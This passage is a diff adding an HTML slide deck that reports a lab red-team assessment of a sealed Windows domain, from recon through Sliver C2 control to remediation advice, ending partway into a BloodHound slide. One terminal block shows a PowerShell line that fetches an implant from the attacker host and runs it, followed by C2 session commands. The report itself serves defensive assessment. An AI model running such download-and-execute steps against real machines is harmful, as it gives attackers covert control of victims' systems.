@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Red Team Security Assessment — Wave One &amp; Two</title>
+<style>
+/* ============================================================
+   DESIGN TOKENS
+   ============================================================ */
+:root{
+  --bg:#080b12;
+  --bg-2:#0c111b;
+  --panel:#111826;
+  --panel-2:#161f30;
+  --panel-line:rgba(255,255,255,0.08);
+  --ink:#eef3fb;
+  --ink-soft:#cbd6e6;
+  --muted:#8695ab;
+  --faint:#5f6d82;
+
+  --cyan:#2fe3d0;
+  --cyan-deep:#12b6c9;
+  --blue:#4aa3ff;
+  --violet:#9c8cff;
+
+  --danger:#ff5f5f;
+  --danger-deep:#d03b3b;
+  --warn:#fab219;
+  --serious:#ec835a;
+  --good:#2ee6a6;
+  --good-deep:#0ca30c;
+
+  --mono:ui-monospace,"SF Mono","JetBrains Mono",Menlo,Consolas,monospace;
+  --sans:"Inter",system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+
+  --radius:18px;
+  --slide-w:1280px;
+  --slide-h:720px;
+}
+
+*{box-sizing:border-box;margin:0;padding:0}
+html,body{height:100%}
+body{
+  font-family:var(--sans);
+  background:
+    radial-gradient(1200px 700px at 82% -8%, rgba(47,227,208,0.10), transparent 60%),
+    radial-gradient(1000px 620px at 8% 108%, rgba(74,163,255,0.10), transparent 60%),
+    var(--bg);
+  color:var(--ink);
+  font-size:18px;
+  line-height:1.5;
+  overflow:hidden;
+  -webkit-font-smoothing:antialiased;
+}
+
+/* ============================================================
+   STAGE  (scales the fixed-size slide to the viewport)
+   ============================================================ */
+#stage{
+  position:fixed; inset:0;
+  display:flex; align-items:center; justify-content:center;
+}
+#scaler{
+  width:var(--slide-w); height:var(--slide-h);
+  position:relative;
+  transform-origin:center center;
+}
+.slide{
+  position:absolute; inset:0;
+  width:var(--slide-w); height:var(--slide-h);
+  padding:64px 76px;
+  display:none;
+  flex-direction:column;
+  background:
+    linear-gradient(180deg, rgba(255,255,255,0.02), transparent 30%),
+    var(--bg-2);
+  border:1px solid var(--panel-line);
+  border-radius:22px;
+  box-shadow:0 40px 120px rgba(0,0,0,0.55);
+  overflow:hidden;
+}
+.slide.active{display:flex; animation:fade .45s ease both}
+@keyframes fade{from{opacity:0;transform:translateY(10px) scale(.995)}to{opacity:1;transform:none}}
+
+/* decorative corner grid */
+.slide::before{
+  content:""; position:absolute; inset:0; pointer-events:none;
+  background-image:
+    linear-gradient(rgba(255,255,255,0.025) 1px, transparent 1px),
+    linear-gradient(90deg, rgba(255,255,255,0.025) 1px, transparent 1px);
+  background-size:44px 44px;
+  mask-image:radial-gradient(900px 500px at 100% 0%, #000, transparent 70%);
+  opacity:.5;
+}
+.slide > *{position:relative; z-index:1}
+
+/* ============================================================
+   SHARED TYPOGRAPHY
+   ============================================================ */
+.kicker{
+  display:inline-flex; align-items:center; gap:10px;
+  font-size:16px; font-weight:700; letter-spacing:.16em; text-transform:uppercase;
+  color:var(--cyan);
+  margin-bottom:18px;
+}
+.kicker::before{content:""; width:26px; height:2px; background:var(--cyan); border-radius:2px}
+.kicker.danger{color:var(--danger)} .kicker.danger::before{background:var(--danger)}
+.kicker.warn{color:var(--warn)} .kicker.warn::before{background:var(--warn)}
+.kicker.good{color:var(--good)} .kicker.good::before{background:var(--good)}
+
+h1.title{font-size:64px; line-height:1.03; font-weight:800; letter-spacing:-.02em}
+h2.headline{font-size:44px; line-height:1.08; font-weight:800; letter-spacing:-.015em; margin-bottom:8px}
+.sub{font-size:21px; color:var(--muted); font-weight:500; max-width:62ch}
+.lede{font-size:23px; line-height:1.5; color:var(--ink-soft); max-width:70ch}
+b,strong{color:#fff; font-weight:700}
+.hl-c{color:var(--cyan)} .hl-r{color:var(--danger)} .hl-w{color:var(--warn)} .hl-g{color:var(--good)}
+.mono{font-family:var(--mono)}
+
+.content{margin-top:30px; flex:1; min-height:0}
+
+/* ============================================================
+   CARDS / GRIDS
+   ============================================================ */
+.grid{display:grid; gap:20px}
+.g2{grid-template-columns:1fr 1fr}
+.g3{grid-template-columns:repeat(3,1fr)}
+.g4{grid-template-columns:repeat(4,1fr)}
+
+.card{
+  background:linear-gradient(180deg, var(--panel-2), var(--panel));
+  border:1px solid var(--panel-line);
+  border-radius:var(--radius);
+  padding:24px 26px;
+  position:relative;
+}
+.card .ct{font-size:16px; font-weight:700; letter-spacing:.1em; text-transform:uppercase; color:var(--muted); margin-bottom:12px}
+.card p{font-size:19px; color:var(--ink-soft); line-height:1.45}
+.card .big{font-size:20px; color:#fff; font-weight:700; margin-bottom:6px}
+.card.accent{border-color:rgba(47,227,208,0.35)}
+.card.accent::after{content:""; position:absolute; left:0; top:22px; bottom:22px; width:4px; border-radius:4px; background:var(--cyan)}
+.card.danger{border-color:rgba(255,95,95,0.38)}
+.card.danger::after{content:""; position:absolute; left:0; top:22px; bottom:22px; width:4px; border-radius:4px; background:var(--danger)}
+.card.good{border-color:rgba(46,230,166,0.35)}
+.card.good::after{content:""; position:absolute; left:0; top:22px; bottom:22px; width:4px; border-radius:4px; background:var(--good)}
+.card.pad-l{padding-left:34px}
+
+/* stat tiles */
+.stat .num{font-size:52px; font-weight:800; letter-spacing:-.02em; line-height:1; color:#fff; font-variant-numeric:tabular-nums}
+.stat .num.c{color:var(--cyan)} .stat .num.r{color:var(--danger)} .stat .num.g{color:var(--good)} .stat .num.w{color:var(--warn)}
+.stat .lab{font-size:17px; color:var(--muted); margin-top:10px; font-weight:600}
+
+/* terminal block */
+.term{
+  background:#05070c; border:1px solid rgba(255,255,255,0.09); border-radius:14px;
+  font-family:var(--mono); font-size:16.5px; line-height:1.65; color:#c9d6e8;
+  padding:18px 20px 18px 20px; overflow:hidden;
+}
+.term .bar{display:flex; gap:7px; margin:-4px 0 12px}
+.term .bar i{width:11px; height:11px; border-radius:50%; display:inline-block}
+.term .bar i:nth-child(1){background:#ff5f56}.term .bar i:nth-child(2){background:#ffbd2e}.term .bar i:nth-child(3){background:#27c93f}
+.term .p{color:var(--cyan)} .term .g{color:var(--good)} .term .r{color:var(--danger)} .term .w{color:var(--warn)} .term .d{color:var(--faint)}
+.term .cmd{color:#fff}
+
+ul.clean{list-style:none}
+ul.clean li{position:relative; padding-left:30px; font-size:20px; color:var(--ink-soft); margin-bottom:14px; line-height:1.4}
+ul.clean li::before{content:""; position:absolute; left:2px; top:11px; width:9px; height:9px; border-radius:50%; background:var(--cyan)}
+ul.clean.r li::before{background:var(--danger)}
+ul.clean.g li::before{background:var(--good)}
+
+.pill{display:inline-block; font-size:14px; font-weight:700; letter-spacing:.06em; padding:5px 12px; border-radius:999px; border:1px solid var(--panel-line); color:var(--ink-soft); background:rgba(255,255,255,0.03)}
+.pill.att{font-family:var(--mono); color:var(--violet); border-color:rgba(156,140,255,.35); background:rgba(156,140,255,.08)}
+
+/* ============================================================
+   KILL CHAIN
+   ============================================================ */
+.chain{display:flex; align-items:stretch; gap:0; width:100%}
+.phase{
+  flex:1; background:linear-gradient(180deg,var(--panel-2),var(--panel));
+  border:1px solid var(--panel-line); border-radius:16px; padding:20px 18px; position:relative;
+}
+.phase .n{font-family:var(--mono); font-size:15px; color:var(--cyan); font-weight:700}
+.phase h4{font-size:20px; margin:6px 0 10px; color:#fff}
+.phase p{font-size:16px; color:var(--muted); line-height:1.4}
+.arrow{display:flex; align-items:center; justify-content:center; width:44px; color:var(--faint); font-size:26px; flex:0 0 44px}
+.phase.gap{border-color:rgba(255,95,95,0.45)}
+.phase.gap .n{color:var(--danger)}
+
+/* ============================================================
+   RISK HEATMAP
+   ============================================================ */
+.heat-wrap{display:flex; gap:36px; align-items:flex-start}
+.heat{display:grid; grid-template-columns:auto repeat(5,84px); grid-auto-rows:64px; gap:6px}
+.heat .axl{display:flex; align-items:center; justify-content:center; color:var(--muted); font-size:15px; font-weight:700}
+.heat .yl{writing-mode:vertical-rl; transform:rotate(180deg)}
+.cell{border-radius:10px; display:flex; align-items:center; justify-content:center; font-weight:800; font-size:15px; color:#06121b; position:relative}
+.cell.f{background:rgba(255,255,255,0.04); border:1px solid var(--panel-line)}
+.cell .dot{position:absolute; font-size:12px}
+.lg-good{background:var(--good-deep)} .lg-warn{background:var(--warn)} .lg-ser{background:var(--serious)} .lg-crit{background:var(--danger-deep); color:#fff}
+.heat .corner{}
+.xlabels{display:grid; grid-template-columns:auto repeat(5,84px); gap:6px; margin-top:8px}
+.xlabels span{text-align:center; color:var(--faint); font-size:13px}
+.legend{display:flex; flex-direction:column; gap:14px}
+.legend .li{display:flex; gap:12px; align-items:flex-start}
+.legend .sw{width:22px; height:22px; border-radius:6px; flex:0 0 22px; margin-top:2px}
+.legend .li b{display:block; font-size:17px}
+.legend .li span{font-size:15px; color:var(--muted)}
+
+/* ============================================================
+   TITLE + CLOSING
+   ============================================================ */
+.slide.cover{justify-content:center; padding:76px 90px;
+  background:
+    radial-gradient(900px 520px at 78% 12%, rgba(47,227,208,0.14), transparent 62%),
+    radial-gradient(760px 480px at 12% 96%, rgba(74,163,255,0.12), transparent 60%),
+    linear-gradient(180deg,#0b1220,#070a11);
+}
+.cover .brandrow{display:flex; align-items:center; gap:14px; margin-bottom:34px}
+.logo{width:44px; height:44px; border-radius:12px; display:grid; place-items:center;
+  background:linear-gradient(135deg,var(--cyan),var(--blue)); color:#04121a; font-weight:900; font-size:22px}
+.cover .who{font-size:16px; letter-spacing:.14em; text-transform:uppercase; color:var(--muted); font-weight:700}
+.cover h1{font-size:74px; line-height:1.0; margin:8px 0 22px}
+.cover .strap{font-size:24px; color:var(--ink-soft); max-width:60ch; line-height:1.45}
+.metarow{display:flex; gap:40px; margin-top:44px; flex-wrap:wrap}
+.metarow .m .k{font-size:14px; letter-spacing:.12em; text-transform:uppercase; color:var(--faint); font-weight:700}
+.metarow .m .v{font-size:19px; color:#fff; font-weight:600; margin-top:5px}
+.badge-auth{position:absolute; top:40px; right:48px; font-size:13px; font-weight:700; letter-spacing:.1em; text-transform:uppercase;
+  color:var(--good); border:1px solid rgba(46,230,166,.4); background:rgba(46,230,166,.08); padding:8px 14px; border-radius:999px}
+
+/* two column split */
+.split{display:grid; grid-template-columns:1fr 1fr; gap:28px; height:100%}
+.split.w6040{grid-template-columns:1.25fr .9fr}
+.vcenter{align-self:center}
+
+.callout{border-left:4px solid var(--danger); background:rgba(255,95,95,0.07); padding:16px 22px; border-radius:0 12px 12px 0; font-size:20px; color:var(--ink-soft)}
+.callout.g{border-color:var(--good); background:rgba(46,230,166,.07)}
+.callout.c{border-color:var(--cyan); background:rgba(47,227,208,.07)}
+
+/* ============================================================
+   CHROME:  progress, footer, controls
+   ============================================================ */
+#progress{position:fixed; top:0; left:0; height:3px; background:linear-gradient(90deg,var(--cyan),var(--blue)); width:0; z-index:50; transition:width .35s ease}
+#footer{position:fixed; bottom:16px; left:0; right:0; display:flex; align-items:center; justify-content:space-between;
+  padding:0 26px; z-index:40; pointer-events:none; font-size:14px; color:var(--faint)}
+#footer .ftitle{color:var(--muted); font-weight:600; letter-spacing:.02em}
+.fnum{font-variant-numeric:tabular-nums; color:var(--ink-soft); font-weight:700; font-size:14px; display:flex; align-items:center; padding:0 6px; min-width:58px; justify-content:center}
+#nav{position:fixed; bottom:12px; left:50%; transform:translateX(-50%); z-index:41; display:flex; gap:8px; align-items:center; pointer-events:auto}
+#nav button{background:var(--panel); border:1px solid var(--panel-line); color:var(--ink-soft); width:40px; height:36px;
+  border-radius:10px; cursor:pointer; font-size:16px; transition:.15s}
+#nav button:hover{background:var(--panel-2); color:#fff; border-color:var(--cyan)}
+.hint{position:fixed; bottom:20px; right:26px; z-index:40; font-size:12.5px; color:var(--faint)}
+kbd{font-family:var(--mono); background:var(--panel); border:1px solid var(--panel-line); border-radius:6px; padding:1px 7px; font-size:12px; color:var(--ink-soft)}
+
+@media print{
+  body{overflow:visible; background:#fff}
+  #progress,#footer,#nav,.hint{display:none}
+  #stage{position:static}
+  #scaler{transform:none!important; width:auto; height:auto}
+  .slide{display:flex!important; position:static; page-break-after:always; box-shadow:none; margin:0 auto 0; border-radius:0}
+}
+</style>
+</head>
+<body data-palette="#0ca30c,#fab219,#ec835a,#d03b3b">
+
+<div id="progress"></div>
+
+<div id="stage">
+  <div id="scaler">
+
+  <!-- ============ 1. COVER ============ -->
+  <section class="slide cover active" data-title="Title">
+    <div class="badge-auth">✓ Authorized · Isolated Lab</div>
+    <div class="brandrow">
+      <div class="logo">63</div>
+      <div class="who">63 SATS · Cyber Security Force — VAPT</div>
+    </div>
+    <h1>Red Team Security<br>Assessment</h1>
+    <div class="strap">From first network scan to full remote control of a domain workstation — <b>and what it takes to stop it.</b> Wave One &amp; Wave Two engagement report.</div>
+    <div class="metarow">
+      <div class="m"><div class="k">Analyst</div><div class="v">Kshitij Bhatt · Security Eng. Intern</div></div>
+      <div class="m"><div class="k">Target</div><div class="v">corp.local (host-only lab)</div></div>
+      <div class="m"><div class="k">Window</div><div class="v">15–28 Jun 2026</div></div>
+      <div class="m"><div class="k">Approach</div><div class="v">Purple Team (Red + Blue)</div></div>
+    </div>
+  </section>
+
+  <!-- ============ 2. TL;DR ============ -->
+  <section class="slide" data-title="The headline">
+    <span class="kicker danger">The bottom line</span>
+    <h2 class="headline">One employee running one file = full remote access.</h2>
+    <div class="content">
+      <div class="grid g4" style="margin-bottom:26px">
+        <div class="card stat accent"><div class="num c">&lt;4<span style="font-size:26px"> min</span></div><div class="lab">Zero to live C2 session</div></div>
+        <div class="card stat danger"><div class="num r">0</div><div class="lab">Antivirus alerts raised</div></div>
+        <div class="card stat danger"><div class="num r">3&times;</div><div class="lab">Malware ran — logged nothing*</div></div>
+        <div class="card stat good"><div class="num g">4</div><div class="lab">Fixes that close the gap</div></div>
+      </div>
+      <div class="callout">In a real network with this exact configuration, an attacker who tricks <b>one</b> user into opening a file gains <b class="hl-r">persistent, encrypted control</b> of the machine — and, because nothing was being logged, could stay <b>invisible for months.</b></div>
+      <p style="color:var(--faint); font-size:15px; margin-top:16px">* Process-creation logging is <b>off by default on Windows</b>. The first three executions left no trace until auditing was manually switched on.</p>
+    </div>
+  </section>
+
+  <!-- ============ 3. ENGAGEMENT AT A GLANCE ============ -->
+  <section class="slide" data-title="At a glance">
+    <span class="kicker">Engagement at a glance</span>
+    <h2 class="headline">What we tested, and how</h2>
+    <div class="content grid g3">
+      <div class="card"><div class="ct">Scope — Wave One</div><div class="big">Initial Access</div><p>Get in and hold a foothold as a normal user. Recon → payload → delivery → command-and-control.</p></div>
+      <div class="card"><div class="ct">Scope — Wave Two</div><div class="big">Post-Exploitation</div><p>From that foothold: map the domain (BloodHound) and steal credentials (AS-REP Roasting).</p></div>
+      <div class="card"><div class="ct">Environment</div><div class="big">Sealed lab</div><p>Host-only network <span class="mono">192.168.56.0/24</span>, no internet route, fully authorized. No real systems touched.</p></div>
+      <div class="card accent"><div class="ct">Method</div><div class="big">Purple Team</div><p>Attack → check the logs → tune defenses → repeat. Every offensive test produces a measurable defensive fix.</p></div>
+      <div class="card"><div class="ct">Framework</div><div class="big">MITRE ATT&amp;CK</div><p>Every step mapped to a known adversary technique, so findings map to industry detections.</p></div>
+      <div class="card"><div class="ct">Domain</div><div class="big">corp.local</div><p>3 users in scope: <span class="mono">jdoe</span> (login), <span class="mono">asmith</span> (weak pwd), <span class="mono">admin_install</span> (service acct).</p></div>
+    </div>
+  </section>
+
+  <!-- ============ 4. KILL CHAIN ============ -->
+  <section class="slide" data-title="Kill chain">
+    <span class="kicker">Wave One · Attack path</span>
+    <h2 class="headline">The full intrusion, in four moves</h2>
+    <div class="content" style="display:flex; flex-direction:column; justify-content:center">
+      <div class="chain">
+        <div class="phase"><div class="n">PHASE 1</div><h4>Recon</h4><p>Scan the subnet. The DC leaks the domain name. The workstation firewall blocks every inbound port.</p></div>
+        <div class="arrow">→</div>
+        <div class="phase"><div class="n">PHASE 2</div><h4>Build payload</h4><p>Stand up a Sliver C2 listener; compile an unsigned Windows implant that calls home over encrypted mTLS.</p></div>
+        <div class="arrow">→</div>
+        <div class="phase"><div class="n">PHASE 3</div><h4>Deliver &amp; run</h4><p>User downloads &amp; runs the file from Downloads. Defender stays silent.</p></div>
+        <div class="arrow">→</div>
+        <div class="phase gap"><div class="n">PHASE 4</div><h4>Control</h4><p>Live session as <span class="mono">corp\jdoe</span>. Arbitrary commands on the workstation.</p></div>
+      </div>
+      <div class="callout c" style="margin-top:30px">Inbound was locked down — so the attack pivoted to the one door left open: <b>getting the user to run the code themselves.</b> That single insight shaped the whole engagement.</div>
+    </div>
+  </section>
+
+  <!-- ============ 5. RECON ============ -->
+  <section class="slide" data-title="Phase 1 · Recon">
+    <span class="kicker">Phase 1 · Reconnaissance</span>
+    <h2 class="headline">The network told us where to hit</h2>
+    <div class="content split">
+      <div>
+        <div class="card danger" style="margin-bottom:18px"><div class="ct">Domain Controller (.100)</div><p><b>Gave itself away instantly.</b> Its LDAP banner printed <span class="mono hl-r">corp.local</span> unprompted — the domain name, for free, before we did anything.</p></div>
+        <div class="card good"><div class="ct">Workstation (.101)</div><p><b>Well defended at the perimeter.</b> Firewall silently dropped <b>65,533 of 65,535</b> ports — ruling out remote exploits entirely.</p></div>
+      </div>
+      <div class="vcenter">
+        <div class="term">
+          <div class="bar"><i></i><i></i><i></i></div>
+          <div><span class="d"># nmap — Domain Controller</span></div>
+          <div><span class="g">88/tcp</span>  open kerberos <span class="d">← it's a DC</span></div>
+          <div><span class="g">389/tcp</span> open ldap  <span class="r">Domain: corp.local</span></div>
+          <div><span class="g">445/tcp</span> open smb   <span class="d">signing required ✓</span></div>
+          <div style="margin-top:12px"><span class="d"># nmap — Workstation</span></div>
+          <div><span class="w">Not shown: 65,533 filtered ports</span></div>
+          <div><span class="g">135/tcp</span> open msrpc</div>
+          <div class="d" style="margin-top:8px">firewall ON → no remote way in</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 6. PAYLOAD + DELIVERY ============ -->
+  <section class="slide" data-title="Phases 2–3 · Payload">
+    <span class="kicker">Phases 2–3 · Weaponize &amp; deliver</span>
+    <h2 class="headline">An unsigned file, downloaded and run by the user</h2>
+    <div class="content split">
+      <div class="vcenter">
+        <ul class="clean">
+          <li><b>Sliver C2</b> listener started on Kali over encrypted <b>mTLS</b> (port 8888).</li>
+          <li>A Windows implant (<span class="mono">implant.exe</span>) compiled against it — <b class="hl-r">no code-signing certificate</b>.</li>
+          <li>Served from a one-line Python web server; the user pulled it into <b>Downloads</b> and ran it.</li>
+          <li>Within seconds it <b class="hl-c">called home</b> — three separate sessions received.</li>
+        </ul>
+        <div class="callout" style="margin-top:8px">This is the <b>#1 real-world entry point</b>: a user executing something from their Downloads or Temp folder.</div>
+      </div>
+      <div class="vcenter">
+        <div class="term">
+          <div class="bar"><i></i><i></i><i></i></div>
+          <div><span class="p">PS&gt;</span> <span class="cmd">iwr http://192.168.56.5:8080/implant.exe -OutFile ~\Downloads\implant.exe</span></div>
+          <div><span class="p">PS&gt;</span> <span class="cmd">&amp; ~\Downloads\implant.exe</span></div>
+          <div style="margin-top:14px" class="d">— Sliver console —</div>
+          <div><span class="g">[*] Session</span> 659208f5  DESKTOP-POSDUOE</div>
+          <div><span class="g">[*] Session</span> 2ab6c04f  DESKTOP-POSDUOE</div>
+          <div><span class="g">[*] Session</span> 6fa927fe  DESKTOP-POSDUOE</div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 7. C2 ACHIEVED ============ -->
+  <section class="slide" data-title="Phase 4 · Control">
+    <span class="kicker danger">Phase 4 · Command &amp; Control</span>
+    <h2 class="headline">Full control, as the logged-in user</h2>
+    <div class="content split w6040">
+      <div class="vcenter">
+        <p class="lede" style="margin-bottom:22px">One command tells the whole story: <b>arbitrary command execution on a domain-joined workstation</b>, running in the victim's own context — over an encrypted channel that egress filtering never stopped.</p>
+        <div class="grid g2">
+          <div class="card stat"><div class="num c">CORP\jdoe</div><div class="lab">Confirmed session identity</div></div>
+          <div class="card stat"><div class="num">Win 10</div><div class="lab">build 26200 · PID 3064</div></div>
+        </div>
+      </div>
+      <div class="vcenter">
+        <div class="term">
+          <div class="bar"><i></i><i></i><i></i></div>
+          <div><span class="p">sliver&gt;</span> <span class="cmd">use dadcacce</span></div>
+          <div><span class="p">sliver&gt;</span> <span class="cmd">whoami</span></div>
+          <div><span class="g">→ Current Token ID: CORP\jdoe</span></div>
+          <div style="margin-top:10px"><span class="p">sliver&gt;</span> <span class="cmd">info</span></div>
+          <div><span class="d">Hostname:</span> DESKTOP-POSDUOE</div>
+          <div><span class="d">User:</span> CORP\jdoe</div>
+          <div><span class="d">Transport:</span> <span class="r">mTLS (encrypted)</span></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 8. THE DETECTION GAP ============ -->
+  <section class="slide" data-title="The detection gap">
+    <span class="kicker danger">The finding that matters most</span>
+    <h2 class="headline">The attack was invisible</h2>
+    <div class="content grid g2" style="align-content:center">
+      <div class="card danger stat"><div class="ct">Windows Defender</div><div class="num r" style="font-size:40px">No record</div><p style="margin-top:12px">The implant downloaded, ran, and beaconed three times. Defender's history shows <b>no entry for the file at all</b>. Never quarantined, never flagged.</p></div>
+      <div class="card danger stat"><div class="ct">Security Event Log</div><div class="num r" style="font-size:40px">Empty</div><p style="margin-top:12px">Process-creation auditing was <b>OFF by default</b>. The first three runs generated <b>zero</b> Event&nbsp;4688 records — until auditing was manually enabled.</p></div>
+      <div style="grid-column:1/-1">
+        <div class="callout"><b>Why this is the headline finding:</b> a Windows machine out of the box doesn't log what programs run. A real attacker gets <b class="hl-r">weeks or months</b> of undetected access. The fix costs nothing — a single Group Policy change.</div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 9. BUSINESS RISK ============ -->
+  <section class="slide" data-title="Business risk">
+    <span class="kicker danger">What this means in production</span>
+    <h2 class="headline">Blast radius</h2>
+    <div class="content split">
+      <div class="vcenter">
+        <p class="lede">An attacker with this foothold reaches, within minutes:</p>
+        <ul class="clean r" style="margin-top:20px">
+          <li>Every <b>domain-joined workstation</b></li>
+          <li>Shared <b>network drives</b> and file servers</li>
+          <li><b>Email</b> and internal business applications</li>
+          <li>Anything gated by <b>Active Directory credentials</b></li>
+        </ul>
+      </div>
+      <div class="vcenter">
+        <div class="card danger" style="padding:30px">
+          <div class="ct">Time to compromise</div>
+          <div class="stat"><div class="num r">&lt; 4 minutes</div></div>
+          <p style="margin-top:14px">from an idle attacker to a live, encrypted command channel.</p>
+          <hr style="border:none; border-top:1px solid var(--panel-line); margin:22px 0">
+          <div class="ct">Time to detection</div>
+          <div class="stat"><div class="num w" style="font-size:40px">Indefinite</div></div>
+          <p style="margin-top:14px">as configured, with no logging and no alerting.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 10. WHAT HELD ============ -->
+  <section class="slide" data-title="What held">
+    <span class="kicker good">A fair assessment — what worked</span>
+    <h2 class="headline">Three defenses that did hold</h2>
+    <div class="content grid g3" style="align-content:center">
+      <div class="card good"><div class="ct">Least Privilege</div><p>As <span class="mono">jdoe</span> we <b>could not</b> change the audit policy or read the Security log — those needed an admin. User separation worked correctly.</p></div>
+      <div class="card good"><div class="ct">SMB Signing</div><p>The DC <b>enforces SMB signing</b> — the correct default. It blocks an entire class of NTLM relay / lateral-movement attacks before they start.</p></div>
+      <div class="card good"><div class="ct">Inbound Firewall</div><p>The workstation firewall <b>dropped all inbound</b> traffic — which is exactly why remote exploitation was a dead end. Half the job done right.</p></div>
+      <div style="grid-column:1/-1"><div class="callout g">The problem was never the front door. It was the <b>lack of egress filtering</b> and <b>lack of logging</b> once code was already running inside.</div></div>
+    </div>
+  </section>
+
+  <!-- ============ 11. TOP 4 RECOMMENDATIONS ============ -->
+  <section class="slide" data-title="Top recommendations">
+    <span class="kicker">Priorities · easy-to-fix vs. impact</span>
+    <h2 class="headline">Four fixes, in order</h2>
+    <div class="content grid g2" style="align-content:center">
+      <div class="card accent pad-l"><div class="big"><span class="hl-c">1.</span> Turn on process logging</div><p>Enable <b>Audit Process Creation</b> (with command line) domain-wide via GPO, and forward logs to a SIEM/EDR someone actually watches. <b>Cost: near zero.</b></p></div>
+      <div class="card accent pad-l"><div class="big"><span class="hl-c">2.</span> Application control</div><p>Deploy <b>AppLocker / WDAC</b> to block executables running from user-writable paths — Downloads, Temp, AppData.</p></div>
+      <div class="card accent pad-l"><div class="big"><span class="hl-c">3.</span> Egress filtering</div><p>Block outbound traffic on workstations by default. The implant beaconed straight out with <b>nothing in the way</b>.</p></div>
+      <div class="card accent pad-l"><div class="big"><span class="hl-c">4.</span> Re-enable the DC firewall</div><p>Disabled only for lab connectivity. On a production Domain Controller, the host firewall <b>must be on</b>.</p></div>
+    </div>
+  </section>
+
+  <!-- ============ 12. REMEDIATION DEEP DIVE ============ -->
+  <section class="slide" data-title="How the fixes work">
+    <span class="kicker">Remediation · how each control stops the attack</span>
+    <h2 class="headline">The same attack, three times blocked</h2>
+    <div class="content grid g3" style="align-content:center">
+      <div class="card"><div class="ct">AppLocker</div><div class="big">Blocks it before it runs</div><p>Deny rule on <span class="mono">Downloads\*</span>, <span class="mono">Temp\*</span>, <span class="mono">AppData\*</span>. The implant never executes — regardless of what Defender thinks.</p></div>
+      <div class="card"><div class="ct">Sysmon</div><div class="big">Sees what Defender missed</div><p>Logs any process from a Downloads folder (Event&nbsp;1) <b>and</b> the odd outbound connection to port 8888 (Event&nbsp;3) — instantly.</p></div>
+      <div class="card"><div class="ct">Egress firewall</div><div class="big">Kills the phone-home</div><p>Allow only 80/443/53 out, block the rest. The implant would run — but <b>never connect home</b>. No commands received.</p></div>
+      <div style="grid-column:1/-1"><div class="callout c">A detection rule worth writing today: flag any <b>unsigned .exe launching from a Downloads folder</b> with explorer.exe or powershell.exe as its parent.</div></div>
+    </div>
+  </section>
+
+  <!-- ============ 13. RISK HEATMAP ============ -->
+  <section class="slide" data-title="Risk heatmap">
+    <span class="kicker warn">Findings · Likelihood × Impact</span>
+    <h2 class="headline">Where the risk concentrates</h2>
+    <div class="content heat-wrap" style="align-items:center; justify-content:center; gap:56px">
+      <div>
+        <div class="heat">
+          <div class="axl yl" style="grid-row:1/6; grid-column:1">Impact →</div>
+          <div class="cell lg-crit" style="grid-column:2">10</div><div class="cell lg-crit">16</div><div class="cell lg-crit">20</div><div class="cell lg-crit">✦ 25</div><div class="cell lg-crit">✦ 25</div>
+          <div class="cell lg-ser" style="grid-column:2">8</div><div class="cell lg-ser">12</div><div class="cell lg-crit">✦ 16</div><div class="cell lg-crit">20</div><div class="cell lg-crit">20</div>
+          <div class="cell lg-warn" style="grid-column:2">6</div><div class="cell lg-ser">9</div><div class="cell lg-ser">12</div><div class="cell lg-crit">15</div><div class="cell lg-crit">18</div>
+          <div class="cell lg-good" style="grid-column:2">4</div><div class="cell lg-warn">6</div><div class="cell lg-ser">8</div><div class="cell lg-ser">10</div><div class="cell lg-ser">12</div>
+          <div class="cell lg-good" style="grid-column:2">2</div><div class="cell lg-good">3</div><div class="cell lg-warn">4</div><div class="cell lg-warn">5</div><div class="cell lg-ser">6</div>
+        </div>
+        <div class="xlabels"><span></span><span>1</span><span>2</span><span>3</span><span>4</span><span>5</span></div>
+        <div style="text-align:center; color:var(--muted); font-size:15px; margin-top:2px; font-weight:700">Likelihood →</div>
+      </div>
+      <div class="legend">
+        <div class="li"><span class="sw lg-crit"></span><div><b>Critical</b><span>No process auditing · unsigned exec allowed</span></div></div>
+        <div class="li"><span class="sw lg-ser"></span><div><b>Serious</b><span>No egress filter · Defender miss</span></div></div>
+        <div class="li"><span class="sw lg-warn"></span><div><b>Warning</b><span>DC firewall off (lab) · domain leak</span></div></div>
+        <div class="li"><span class="sw lg-good"></span><div><b>Low</b><span>Residual, well-controlled items</span></div></div>
+        <p style="font-size:14px; color:var(--faint); max-width:22ch; margin-top:6px">✦ marks the two top-scoring Wave One findings — both fixed by fixes&nbsp;#1 and&nbsp;#2.</p>
+      </div>
+    </div>
+  </section>
+
+  <!-- ============ 14. WAVE TWO INTRO ============ -->
+  <section class="slide cover" data-title="Wave Two" style="background:radial-gradient(900px 520px at 80% 20%, rgba(156,140,255,0.16), transparent 60%), linear-gradient(180deg,#0b0f1e,#070911)">
+    <div class="brandrow"><div class="logo" style="background:linear-gradient(135deg,var(--violet),var(--blue))">2</div><div class="who">Wave Two · Post-Exploitation Roadmap</div></div>
+    <h1 style="font-size:60px">Where this goes next</h1>
+    <div class="strap">With a standard-user foothold, the next questions are <b>“what can I reach?”</b> and <b>“how fast can I escalate?”</b> Two techniques — neither needs admin rights, neither trips a lockout.</div>
+    <div class="metarow">
+      <div class="m"><div class="k">Technique 1</div><div class="v">BloodHound — map every attack path</div></div>
+      <div class="m"><div class="k">Technique 2</div><div class="v">AS-REP Roasting — steal &amp; crack a hash</div></div>
+    </div>
+  </section>
+
+  <!-- ============ 15. BLOODHOUND ============ -->
+  <section class="slide" data-title="BloodHound">
+    <span class="kicker" style="color:var(--violet)"><span></span>Wave Two · Technique 1</span>
+    <h2 class="headline">BloodHound — Google Maps for attack paths</h2>
+    <div class="content split">
+      <div class="vcenter">
+        <p class="lede" style="margin-bottom:18px">One query maps every user, group, and permission into a graph, then finds the shortest path from <span class="mono">jdoe</span> to <b>Domain Admin</b> — turning days of manual work into a picture read in minutes.</p>
+        <div class="grid g4" style="gap:14px">
+          <div class="card stat" style="padding:16px"><div class="num" style="font-size:34px">7</div><div class="lab">users</div></div>
+          <div class="card stat" style="padding:16px"><div class="num" style="font-size:34px">52</div><div class="lab">groups</div></div>
